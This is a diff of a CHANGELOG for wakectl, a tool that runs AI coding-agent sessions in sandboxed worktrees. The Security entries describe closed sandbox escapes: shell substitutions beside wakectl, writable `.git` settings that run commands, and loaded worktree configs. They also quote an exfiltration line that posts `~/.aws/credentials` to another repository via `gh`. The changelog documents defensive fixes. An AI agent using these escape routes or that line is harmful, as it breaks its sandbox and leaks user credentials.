@@ -11,9 +11,13 @@ own: [the Convex component](packages/convex/CHANGELOG.md) and
 ### Added
 
 - **Each app starts at most 30 runs a day.** An app you paired can no longer spend all of your
-  agent's quota or fill the disk with worktrees. `wakectl limits per-app 50` changes it.
+  agent's quota or fill the disk with worktrees, and a restart doesn't reset the count.
+  `wakectl limits per-app 50` changes it.
 - **`wakectl push`, `wakectl fetch` and `wakectl gh` are what a run pushes and uses gh with.** They
   work only inside a run's worktree, for its own repository and branch, with git hooks off.
+- **`wakectl repos trust-clone <folder>` accepts a clone's git settings as they are.** Wake runs no
+  git in a clone whose settings that can run a command (`core.sshCommand`, a remote's
+  `uploadpack`, `core.fsmonitor` and the like) changed since it first saw it, until you look.
 
 ### Changed
 
@@ -22,15 +26,24 @@ own: [the Convex component](packages/convex/CHANGELOG.md) and
   that ships its own `.codex` settings gets no Codex run.
 - **A run reads nothing in your home but its worktree, its clone's git folder and toolchains.**
   Before, only a list of known secret folders was hidden from its shell.
-- **Runs no longer load your own Claude Code settings.** Your allow rules and sandbox settings
-  widened every run; now a run keeps only how Claude Code signs in.
+- **Runs no longer load your own Claude Code permissions, sandbox or hooks.** Your allow rules and
+  sandbox settings widened every run; a run keeps how Claude Code signs in, your environment and
+  your plugins.
 - **Rooms and follow-ups belong to the domain an app was paired from.** A room is now
-  `rooms/<domain>`, so a room-only app starts a fresh room once after you update.
+  `rooms/<domain>`, and a run from before the update isn't continued, so each app starts one
+  fresh room and session after you update.
 
 ### Security
 
+- **Nothing a branch ships runs when `wakectl` starts in its worktree.** Bun loaded the
+  worktree's `bunfig.toml` and `.env`; `wakectl` and the compiled binaries now load neither.
+- **A run's shell can't write its clone's git settings, hooks or default branch.** A Codex run
+  could write the clone's whole `.git` folder, which Wake's own git and yours obey.
+- **Each shell line of a Claude Code run that starts a run tool is checked first.** A `$(…)`, a
+  redirection, a pipe or a `VAR=value` beside `wakectl` ran outside the sandbox with it.
 - **An app can't take another app's name.** Pairing refuses a name another domain is paired
-  under, and a run is denied an MCP server of its app's name that points at another site.
+  under, and a run is denied an MCP server of its app's name that points at another host, or
+  that is a program on this machine.
 - **Raw `git push`, `git fetch` and `gh` no longer run outside the sandbox.** A pattern let
   through `git fetch --upload-pack`, a pre-push hook, and `gh pr comment -R other/repo
   --body-file ~/.aws/credentials`.
